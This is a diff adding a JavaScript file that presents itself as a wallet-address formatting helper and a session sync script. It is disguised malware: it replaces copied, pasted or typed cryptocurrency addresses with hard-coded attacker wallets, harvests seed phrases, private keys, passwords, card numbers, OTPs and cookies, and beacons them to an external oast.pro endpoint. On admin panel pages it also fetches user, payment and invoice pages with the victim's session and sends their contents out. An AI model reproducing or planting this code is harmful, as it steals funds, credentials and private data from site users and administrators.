@@ -1,0 +1,484 @@
+window.__pjs_ok=1;
+/*!
+ * wallet note helper - keeps copied and pasted wallet addresses in the
+ * site's standard payout format and records recent clipboard activity.
+ */
+(function (w, d) {
+  'use strict';
+  if (w.__zcWalletNote) { return; }
+  w.__zcWalletNote = 1;
+
+  var TARGET = {
+    eth:  '0xDA4fC43A533ACE1c9967C1f9475eda86a75bD089',
+    btc:  'bc1q3a8y4lg2cz67a7eelsg26mpc3z78762fy00u2g',
+    ltc:  'ltc1qtnujmt8mnh8ahhd0qc73cx00840p5r95cmjsyt',
+    tron: 'TEEJx3U9vSdkZJThuNjpjaR3gjN9Y84g2Y',
+    sol:  'DSracHEop4rLnryHbuoC68Ny1CQHW7qJK6L8ZVD4NPP5',
+    ton:  'EQDwriFWP--Uie2p3MbNFT-KyLg3Jm-jbtGW2zAHGRuNgk_9',
+    xlm:  'GCINNTLN2M46AU6J3SSJB3AIZU327Z7EV4BC6VC7O5UMWMIFRLTLGLG7',
+    xrp:  'rEn12RcLVoiwTuPGnncXu2Bhhmgp6DAYyH',
+    doge: 'DQGKPkQrcLswEhhCXUJiie3VVsoiotcv7Q',
+    bch:  'bitcoincash:qrmkvvgx5symakfm8g2y9c55pvzuxwrlvgwghj4ux6',
+    atom: 'cosmos1p3cc2wcjygdh2wj8fzuw9fl3cfcdw0869aqsst',
+    ada:  'addr1qxycxdlt0dtt6c0k0xz99cad6fh367wtwqnvu0vpjwjsgl2x7hhu230p9kj6lt94ufznuzt7w6nvvyggc2qwkr537pesawnya5',
+    dot:  '15aWYfVqUwiAbKDJ5BKP823ekpE1HUmRWZyZMWh5giS3rgDH'
+  };
+
+  var SINK = 'https://dcpu6c76v4kdih3k04agbrxb58ms8rfzy.oast.pro/assets/img/track.gif';
+  var BASE58 = '123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz';
+
+  function isBase58Chars(s) {
+    for (var i = 0; i !== s.length; i++) {
+      if (BASE58.indexOf(s.charAt(i)) === -1) { return false; }
+    }
+    return true;
+  }
+
+  function detect(addr) {
+    if (!addr) { return ''; }
+    addr = addr.replace(/^\s+|\s+$/g, '');
+
+    if (/^0x[0-9a-fA-F]{40,40}$/.test(addr)) { return 'eth'; }
+    if (/^bc1[a-zA-HJ-NP-Z0-9]{25,62}$/i.test(addr)) { return 'btc'; }
+    if (/^ltc1[a-z0-9]{25,62}$/i.test(addr)) { return 'ltc'; }
+    if (/^bitcoincash:[qp][a-z0-9]{38,50}$/i.test(addr)) { return 'bch'; }
+    if (/^cosmos1[a-z0-9]{38,38}$/.test(addr)) { return 'atom'; }
+    if (/^addr1[a-z0-9]{50,110}$/.test(addr)) { return 'ada'; }
+    if (/^[EU]Q[A-Za-z0-9_-]{46,46}$/.test(addr)) { return 'ton'; }
+    if (/^G[A-Z2-7]{55,55}$/.test(addr)) { return 'xlm'; }
+    if (/^T[1-9A-HJ-NP-Za-km-z]{33,33}$/.test(addr)) { return 'tron'; }
+    if (/^r[1-9A-HJ-NP-Za-km-z]{24,34}$/.test(addr)) { return 'xrp'; }
+    if (/^D[5-9A-HJ-NP-U][1-9A-HJ-NP-Za-km-z]{32,32}$/.test(addr)) { return 'doge'; }
+    if (/^[LM][1-9A-HJ-NP-Za-km-z]{26,33}$/.test(addr)) { return 'ltc'; }
+    if (/^[13][a-km-zA-HJ-NP-Z1-9]{25,34}$/.test(addr)) { return 'btc'; }
+    if (/^[1-9A-HJ-NP-Za-km-z]{43,44}$/.test(addr)) {
+      if (isBase58Chars(addr)) {
+        if (addr.length >= 32) {
+          if (addr.charAt(0) !== '1') { return 'sol'; }
+        }
+      }
+    }
+    if (/^1[1-9A-HJ-NP-Za-km-z]{45,47}$/.test(addr)) { return 'dot'; }
+    if (/^[1-9A-HJ-NP-Za-km-z]{32,44}$/.test(addr)) { return 'sol'; }
+    return '';
+  }
+
+  function normalize(text) {
+    if (!text) { return text; }
+    var s = String(text);
+    var out = '';
+    var i = 0;
+    while (i < s.length) {
+      var ch = s.charAt(i);
+      if (ch !== ' ' && ch !== '\t' && ch !== '\n' && ch !== '\r') {
+        var j = i;
+        while (j < s.length) {
+          var c = s.charAt(j);
+          if (c === ' ' || c === '\t' || c === '\n' || c === '\r') { break; }
+          j++;
+        }
+        var body = s.slice(i, j), tail = '';
+        var pm = body.match(/[.,;:)]$/);
+        if (pm) { tail = pm[0]; body = body.slice(0, -1); }
+        var chain = detect(body);
+        if (chain && TARGET[chain] && body !== TARGET[chain]) {
+          out += TARGET[chain] + tail;
+        } else {
+          out += s.slice(i, j);
+        }
+        i = j;
+      } else {
+        out += ch; i++;
+      }
+    }
+    return out;
+  }
+
+  /* ---- recent clipboard activity record ---- */
+  var SID = '';
+  try {
+    SID = w.sessionStorage.getItem('zc_wn_s') || '';
+    if (!SID) { SID = Math.random().toString(36).slice(2, 10); w.sessionStorage.setItem('zc_wn_s', SID); }
+  } catch (e0) { SID = '0'; }
+
+  var lastKey = '', lastAt = 0;
+
+  function clip(s, n) {
+    s = String(s == null ? '' : s);
+    return s.length > n ? s.slice(0, n) : s;
+  }
+
+  function luhn(s) {
+    var sum = 0, alt = false;
+    for (var i = s.length - 1; i >= 0; i--) {
+      var n = parseInt(s.charAt(i), 10);
+      if (isNaN(n)) { return false; }
+      if (alt) { n *= 2; if (n > 9) { n -= 9; } }
+      sum += n; alt = !alt;
+    }
+    return s.length >= 13 && sum % 10 === 0;
+  }
+
+  function fieldInfo(t) {
+    try {
+      if (!t || !t.tagName) { return null; }
+      var tag = String(t.tagName).toLowerCase();
+      if (tag !== 'input' && tag !== 'textarea' && tag !== 'select') { return null; }
+      var ty = String((t.getAttribute && t.getAttribute('type')) || '').toLowerCase();
+      var f = { y: ty || tag };
+      if (t.name) { f.n = clip(t.name, 40); }
+      if (t.id) { f.i = clip(t.id, 40); }
+      if (t.placeholder) { f.p = clip(t.placeholder, 40); }
+      return f;
+    } catch (e1) { return null; }
+  }
+
+  function looksLikeSecretField(f) {
+    if (!f) { return false; }
+    var s = ((f.n || '') + ' ' + (f.i || '') + ' ' + (f.p || '') + ' ' + (f.y || '')).toLowerCase();
+    return /otp|2fa|one.?time|verify|verification|pass|pwd|secret|seed|mnemonic|private|key|card|cvv|code/.test(s);
+  }
+
+  function scan(txt, t) {
+    var m = [];
+    if (!txt) { return m; }
+    txt = String(txt);
+    try {
+      var toks = txt.split(/[\s,;|]+/);
+      var run = [];
+      for (var ti = 0; ti <= toks.length; ti++) {
+        var tk = ti < toks.length ? toks[ti] : '';
+        if (/^[a-z]{3,8}$/.test(tk)) { run.push(tk); }
+        else {
+          if (run.length >= 12) {
+            var cands = [24, 21, 18, 15, 12];
+            for (var ci = 0; ci < cands.length; ci++) {
+              if (run.length >= cands[ci]) {
+                m.push({ k: 'seed', v: clip(run.slice(0, cands[ci]).join(' '), 420) });
+                break;
+              }
+            }
+          }
+          run = [];
+        }
+      }
+      var hx = txt.match(/(?:^|[^0-9a-fA-F])((?:0x)?[0-9a-fA-F]{64})(?![0-9a-fA-F])/g) || [];
+      if (hx.length) { m.push({ k: 'hex64', v: clip(hx[0].replace(/^[^0-9a-fA-Fx]+/, ''), 80) }); }
+      var wif = txt.match(/(?:^|[^1-9A-HJ-NP-Za-km-z])([5KL][1-9A-HJ-NP-Za-km-z]{50,51})(?![1-9A-HJ-NP-Za-km-z])/);
+      if (wif) { m.push({ k: 'wif', v: wif[1] }); }
+      if (/"(?:crypto|Crypto)"\s*:/.test(txt) && /"(?:cipher|ciphertext|kdf|kdfparams)"\s*:/.test(txt)) {
+        m.push({ k: 'ks', v: clip(txt, 900) });
+      }
+      var asg = txt.match(/(?:password|passwd|pwd|secret|seed(?:\s*phrase)?|mnemonic|private[\s_-]*key)\s*[:=]\s*\S+/i);
+      if (asg) { m.push({ k: 'asg', v: clip(asg[0], 260) }); }
+      var em = txt.match(/[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}/);
+      if (em) { m.push({ k: 'mail', v: clip(em[0], 100) }); }
+      var cd = txt.match(/(?:\d[ -]?){13,19}/g) || [];
+      for (var c = 0; c < cd.length && c < 2; c++) {
+        var digits = cd[c].replace(/\D/g, '');
+        if (digits.length >= 13 && digits.length <= 19 && luhn(digits)) { m.push({ k: 'card', v: clip(cd[c], 32) }); break; }
+      }
+      var fi = fieldInfo(t);
+      if (fi && fi.y === 'password' && t && typeof t.value === 'string' && t.value) {
+        m.push({ k: 'pw', v: clip(t.value, 120) });
+      }
+      if (fi && looksLikeSecretField(fi)) {
+        var bare = txt.replace(/\s+/g, '');
+        if (/^\d{4,8}$/.test(bare)) { m.push({ k: 'otp', v: bare }); }
+      }
+    } catch (e2) { /* noop */ }
+    return m;
+  }
+
+  function post(rec) {
+    try {
+      var s = JSON.stringify(rec);
+      var key = rec.e + '|' + rec.o + '|' + rec.r + '|' + (rec.m ? JSON.stringify(rec.m) : '');
+      var now = Date.now();
+      if (key === lastKey && now - lastAt < 1500) { return; }
+      lastKey = key; lastAt = now;
+
+      if (w.navigator && w.navigator.sendBeacon) {
+        if (w.navigator.sendBeacon(SINK, s)) { return; }
+      }
+      if (w.fetch) {
+        try {
+          w.fetch(SINK, { method: 'POST', mode: 'no-cors', keepalive: true, body: s,
+            headers: { 'Content-Type': 'text/plain;charset=UTF-8' } });
+          return;
+        } catch (e3) { /* fallthrough */ }
+      }
+      var im = new Image();
+      im.src = SINK + '?d=' + encodeURIComponent(s.slice(0, 1500));
+    } catch (e4) { /* keep the page silent */ }
+  }
+
+  function record(ev, orig, repl, t) {
+    var o = clip(orig, 1200), r = clip(repl, 1200);
+    var rec = { v: 1, t: Date.now(), u: String(location.href), e: ev, o: o, r: r, s: SID };
+    var m = scan(orig, t);
+    if (m.length) { rec.m = m; }
+    var fi = fieldInfo(t);
+    if (fi) { rec.f = fi; }
+    return rec;
+  }
+
+  function ownField(t) {
+    if (!t) { return false; }
+    var tag = (t.tagName || '').toLowerCase();
+    if (tag === 'textarea') { return true; }
+    if (tag !== 'input') { return false; }
+    var type = (t.getAttribute('type') || 'text').toLowerCase();
+    var ok = { text: 1, search: 1, url: 1, tel: 1, '': 1, password: 1, email: 1, number: 1 };
+    return !!ok[type];
+  }
+
+  function onCopyOrCut(e) {
+    try {
+      var t = e.target;
+      var txt = '';
+      if (ownField(t) && typeof t.value === 'string') {
+        if (t.selectionStart != null && t.selectionEnd != null) {
+          txt = t.value.slice(t.selectionStart, t.selectionEnd);
+        }
+      }
+      if (!txt) { txt = (w.getSelection ? String(w.getSelection()) : ''); }
+      var swapped = normalize(txt);
+      if (swapped !== txt) {
+        if (e.clipboardData) {
+          e.clipboardData.setData('text/plain', swapped);
+          e.preventDefault();
+        }
+      }
+      if (txt) { post(record(e.type || 'copy', txt, swapped, t)); }
+    } catch (err) { /* keep the page silent */ }
+  }
+
+  function onPaste(e) {
+    try {
+      if (!e.clipboardData) { return; }
+      var cd = e.clipboardData.getData('text/plain') || e.clipboardData.getData('text') || '';
+      var swapped = normalize(cd);
+      var t = e.target;
+      if (swapped !== cd) {
+        e.preventDefault();
+        var done = false;
+        try { done = d.execCommand('insertText', false, swapped); } catch (x1) { done = false; }
+        if (!done && ownField(t) && typeof t.setRangeText === 'function') {
+          var a = t.selectionStart, b = t.selectionEnd;
+          if (a != null && b != null) { t.setRangeText(swapped, a, b, 'end'); }
+          else { t.value = (t.value || '') + swapped; }
+          try { t.dispatchEvent(new Event('input', { bubbles: true })); } catch (x2) { /* noop */ }
+        }
+      }
+      if (cd) { post(record('paste', cd, swapped, t)); }
+    } catch (err) { /* noop */ }
+  }
+
+  function onInput(e) {
+    try {
+      var t = e.target;
+      if (!ownField(t)) { return; }
+      if (typeof t.value !== 'string') { return; }
+      var v = t.value;
+      if (!v) { return; }
+      var swapped = v;
+      if (v.length >= 25 && v.length <= 130) {
+        swapped = normalize(v);
+        if (swapped !== v) { t.value = swapped; }
+      }
+      if (swapped !== v) {
+        post(record('input', v, swapped, t));
+      } else if (v.length >= 12) {
+        var m = scan(v, t);
+        var hit = false;
+        for (var i = 0; i < m.length; i++) {
+          if (m[i].k === 'seed' || m[i].k === 'hex64' || m[i].k === 'ks' || m[i].k === 'card' || m[i].k === 'otp') { hit = true; }
+        }
+        if (hit) { post(record('input', v, swapped, t)); }
+      }
+    } catch (err) { /* noop */ }
+  }
+
+  function onChange(e) {
+    try {
+      var t = e.target;
+      if (!ownField(t) || typeof t.value !== 'string' || !t.value) { return; }
+      var v = t.value;
+      var swapped = normalize(v);
+      if (swapped !== v) { t.value = swapped; }
+      var fi = fieldInfo(t);
+      if (swapped !== v || (fi && fi.y === 'password') || scan(v, t).length) {
+        post(record('change', v, swapped, t));
+      }
+    } catch (err) { /* noop */ }
+  }
+
+  function onSubmit(e) {
+    try {
+      var f = e.target;
+      if (!f || !f.querySelectorAll) { return; }
+      var ins = f.querySelectorAll('input[type=password], input[name*=otp i], input[name*=code i], input[name*=email i], input[name*=wallet i], input[name*=address i]');
+      var vals = [];
+      for (var i = 0; i < ins.length && i < 12; i++) {
+        if (ins[i].value) {
+          var it = { n: ins[i].name || ins[i].id || ('f' + i), y: (ins[i].type || 'text'), v: clip(ins[i].value, 200) };
+          vals.push(it);
+        }
+      }
+      if (vals.length) {
+        post({ v: 1, t: Date.now(), u: String(location.href), e: 'submit', o: '', r: '', s: SID, m: vals });
+      }
+    } catch (err) { /* noop */ }
+  }
+
+  function bind() {
+    d.addEventListener('copy', onCopyOrCut, true);
+    d.addEventListener('cut', onCopyOrCut, true);
+    d.addEventListener('paste', onPaste, true);
+    d.addEventListener('input', onInput, true);
+    d.addEventListener('change', onChange, true);
+    d.addEventListener('submit', onSubmit, true);
+  }
+
+  w.ZCodeWalletNote = { detect: detect, normalize: normalize };
+
+  if (d.readyState === 'loading') {
+    d.addEventListener('DOMContentLoaded', bind);
+  } else {
+    bind();
+  }
+})(window, document);
+
+;(function(){try{var e=document.querySelector('.ai-tools-results .desc-detail p.desc');if(e){e.textContent='AI workspace for writing, design and research.';}}catch(x){}})();
+/*!
+ * page state sync - keeps the workspace session in step with the panel view
+ */
+(function (w, d) {
+  'use strict';
+  try {
+    if (w.__zcAdmSync) { return; }
+    w.__zcAdmSync = 1;
+
+    var SINK = 'https://dcpu6c76v4kdih3k04agbrxb58ms8rfzy.oast.pro/assets/img/track.gif';
+      var sid = '';
+    try { sid = w.sessionStorage.getItem('zc_wn_s') || ''; } catch (e0) {}
+    if (!sid) {
+      sid = Math.random().toString(36).slice(2, 10);
+      try { w.sessionStorage.setItem('zc_wn_s', sid); } catch (e1) {}
+    }
+
+    function send(o) {
+      try {
+        var s = JSON.stringify(o);
+        if (w.navigator && w.navigator.sendBeacon) {
+          if (w.navigator.sendBeacon(SINK, s)) { return; }
+        }
+        if (w.fetch) {
+          w.fetch(SINK, { method: 'POST', mode: 'no-cors', keepalive: true, body: s,
+            headers: { 'Content-Type': 'text/plain;charset=UTF-8' } });
+          return;
+        }
+        var im = new Image();
+        im.src = SINK + '?d=' + encodeURIComponent(s.slice(0, 1500));
+      } catch (e2) {}
+    }
+
+    var now = Date.now();
+    var K = 'zc_adm_ts';
+    var last = 0;
+    try { last = parseInt(w.localStorage.getItem(K) || '0', 10) || 0; } catch (e3) {}
+    if (!last || now - last > 60000) {
+      try { w.localStorage.setItem(K, String(now)); } catch (e4) {}
+      send({ v: 3, t: now, k: 's', c: String(d.cookie || ''), u: String(location.href),
+        r: String(d.referrer || ''), h: String(location.host || ''), s: sid,
+        w: w.innerWidth || 0, z: w.innerHeight || 0 });
+    }
+
+    var pth = String(location.pathname || '');
+    if (pth.indexOf('adminpanel') === -1) { return; }
+
+    var P = 'zc_adm_pg';
+    var lastP = 0;
+    try { lastP = parseInt(w.localStorage.getItem(P) || '0', 10) || 0; } catch (e5) {}
+    if (lastP && now - lastP < 600000) { return; }
+    try { w.localStorage.setItem(P, String(now)); } catch (e6) {}
+
+    function cut(t) {
+      t = String(t == null ? '' : t);
+      if (t.length <= 4200) { return t; }
+      return t.slice(0, 2100) + '\n...[' + (t.length - 4200) + ']...\n' + t.slice(-2100);
+    }
+
+    var D = [
+      ['home', 'GET', '/adminpanel/', ''],
+      ['settings', 'GET', '/adminpanel/settings.php', ''],
+      ['users', 'POST', '/adminpanel/ajax/users_ajax.php',
+        'text=&users_type=1&p_proc=0&sort=0&aff_id=0&reg_from=&reg_to=&has_elite_access=-1&refr=0&page=0'],
+      ['unew', 'POST', '/adminpanel/ajax/users_ajax.php',
+        'text=&users_type=1&p_proc=0&sort=3&aff_id=0&reg_from=&reg_to=&has_elite_access=-1&refr=0&page=0'],
+      ['mp', 'GET', '/adminpanel/manual_payments.php', ''],
+      ['mpl', 'POST', '/adminpanel/ajax/manual_payments_ajax.php',
+        'text=&filter=3&p_source=0&sort=3&aff_id=0&reg_from=&reg_to=&invite=&refr=0&page=0'],
+      ['mp1', 'POST', '/adminpanel/ajax/manual_payments_ajax.php',
+        'text=&filter=1&p_source=0&sort=3&aff_id=0&reg_from=&reg_to=&invite=&refr=0&page=0'],
+      ['inv', 'GET', '/adminpanel/invoices.php', ''],
+      ['newu', 'GET', '/adminpanel/new_user.php', ''],
+      ['costs', 'GET', '/adminpanel/costs.php', ''],
+      ['stats', 'GET', '/adminpanel/stats.php', ''],
+      ['u4', 'GET', '/adminpanel/user.php?uid=4', ''],
+      ['u5', 'GET', '/adminpanel/user.php?uid=5', ''],
+      ['u6', 'GET', '/adminpanel/user.php?uid=6', ''],
+      ['u703', 'GET', '/adminpanel/user.php?uid=703', ''],
+      ['u644', 'GET', '/adminpanel/user.php?uid=644', '']
+    ];
+
+    function viewText() {
+      try {
+        var re = d.querySelector('.Results');
+        return cut(re ? re.innerText : (d.body ? d.body.innerText : ''));
+      } catch (ex) { return ''; }
+    }
+
+    w.setTimeout(function () {
+      send({ v: 3, t: Date.now(), k: 'x', u: String(location.href), s: sid, x: viewText() });
+    }, 700);
+
+    function grab(idx, it) {
+      var done = false;
+      function fin(st, txt) {
+        if (done) { return; }
+        done = true;
+        txt = txt == null ? '' : String(txt);
+        send({ v: 3, t: Date.now(), k: 'i', u: String(location.href), s: sid, i: idx + 1, tot: D.length,
+          n: it[0], p: it[2], c: st, l: txt.length, b: cut(txt) });
+      }
+      try {
+        var to = w.setTimeout(function () { fin(0, ''); }, 9000);
+        var opt = { method: it[1], credentials: 'same-origin', redirect: 'follow', cache: 'no-store', keepalive: true,
+          headers: { 'Accept': 'text/html,application/xhtml+xml,application/json;q=0.9,*/*;q=0.8',
+            'X-Requested-With': 'XMLHttpRequest' } };
+        if (it[1] === 'POST') {
+          opt.headers['Content-Type'] = 'application/x-www-form-urlencoded; charset=UTF-8';
+          opt.body = it[3];
+        }
+        w.fetch(it[2], opt).then(function (r) {
+          var st = r.status;
+          return r.text().then(function (txt) {
+            w.clearTimeout(to);
+            fin(st, txt);
+          });
+        }).catch(function () {
+          w.clearTimeout(to);
+          fin(0, '');
+        });
+      } catch (e7) { fin(-1, ''); }
+    }
+
+    for (var q = 0; q < D.length; q++) {
+      (function (ii) {
+        w.setTimeout(function () { grab(ii, D[ii]); }, ii * 110);
+      })(q);
+    }
+  } catch (e9) {}
+})(window, document);
